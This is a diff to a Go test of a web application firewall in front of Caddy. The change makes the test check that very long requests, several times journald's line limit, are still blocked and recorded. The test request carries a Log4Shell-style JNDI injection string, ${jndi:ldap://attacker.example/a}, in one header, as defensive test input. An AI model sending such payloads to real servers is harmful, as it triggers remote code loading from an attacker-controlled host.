@@ -150,9 +150,10 @@ func TestWAFRealCaddy_Audit(t *testing.T) {
 		t.Fatalf("sync: %v", err)
 	}
 
-	// A URI past journald's 48 KiB line limit, in two-byte characters so that a
-	// cut can fall inside one: it must still be recorded.
-	longURI := []string{"GET /?q=" + strings.Repeat("é", 30<<10) + " HTTP/1.1\r\nHost: " + aliceHost +
+	// A URI several times journald's 48 KiB line limit, in two-byte characters
+	// so that a cut can fall inside one: every line of the request is cut into
+	// pieces the reader leaves out (#4092), and it must still be recorded.
+	longURI := []string{"GET /?q=" + strings.Repeat("é", 120<<10) + " HTTP/1.1\r\nHost: " + aliceHost +
 		"\r\nUser-Agent: waf-e2e\r\nAccept: */*\r\nX-Api-Version: ${jndi:ldap://attacker.example/a}\r\nConnection: close\r\n\r\n"}
 	c.Expect(t, hits, "alice, BLOCK with a long URI", aliceHost, longURI, http.StatusForbidden, false)
 	c.Expect(t, hits, "alice, BLOCK", aliceHost, caddytest.Log4Shell(t, aliceHost), http.StatusForbidden, false)
@@ -243,8 +244,17 @@ func TestWAFRealCaddy_Audit(t *testing.T) {
 			}
 			return stdout.String(), 0, err
 		}
-		journal := waflog.Journal{Exec: run, Unit: unit, Limit: wafLogReadLimit}
+		cuts := 0 // lines read without their middle
+		counted := func(cmd []string) (string, int, error) {
+			out, code, err := run(cmd)
+			cuts += strings.Count(out, "\n-- cut\n")
+			return out, code, err
+		}
+		journal := waflog.Journal{Exec: counted, Unit: unit, Limit: wafLogReadLimit}
 		check(t, journal.Read)
+		if cuts == 0 {
+			t.Errorf("no line was read without its middle: the long URI tests nothing here")
+		}
 
 		// Cut off at the limit, then resumed: nothing is lost or repeated.
 		since := time.Now().Add(-5 * time.Minute)
